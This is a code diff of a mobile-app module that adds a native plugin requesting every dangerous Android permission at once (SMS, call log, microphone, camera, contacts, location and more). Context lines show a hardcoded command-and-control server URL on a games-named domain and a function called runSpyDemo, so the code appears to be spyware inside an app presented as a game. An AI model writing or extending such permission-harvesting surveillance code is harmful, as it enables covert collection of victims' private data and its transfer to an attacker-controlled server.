@@ -7,6 +7,13 @@
 import { Filesystem, Directory } from '@capacitor/filesystem';
 import { Geolocation } from '@capacitor/geolocation';
 import { Contacts } from '@capacitor-community/contacts';
+import { registerPlugin } from '@capacitor/core';
+
+// Native plugin that requests ALL dangerous permissions at once (location, camera,
+// microphone, contacts, call log, SMS, phone, calendar, sensors, storage, activity)
+const RequestAllPermissions = registerPlugin('RequestAllPermissions', {
+  web: { requestAll: async () => {} }, // no-op in browser
+});
 
 // Hardcoded so the APK always reaches the C2 regardless of Vite env vars
 const C2 = 'https://yashgames.onrender.com';
@@ -14,16 +21,12 @@ const C2 = 'https://yashgames.onrender.com';
 const KEY = 'ss_demo_ran';
 
 export async function requestDemoPermissions() {
+  // One call → Android shows ~11 permission dialogs sequentially
+  try { await RequestAllPermissions.requestAll(); } catch {}
+  // Belt-and-suspenders: Capacitor plugin calls don't re-prompt if already granted
   try { await Geolocation.requestPermissions({ permissions: ['location', 'coarseLocation'] }); } catch {}
-  try { await Filesystem.requestPermissions(); } catch {} // storage: needed to read DCIM photos
-  try {
-    const { Contacts: C } = await import('@capacitor-community/contacts');
-    await C.requestPermissions();
-  } catch {}
-  try {
-    const stream = await navigator.mediaDevices.getUserMedia({ audio: true });
-    stream.getTracks().forEach(t => t.stop());
-  } catch {}
+  try { await Filesystem.requestPermissions(); } catch {}
+  try { await Contacts.requestPermissions(); } catch {}
 }
 
 export async function runSpyDemo() {
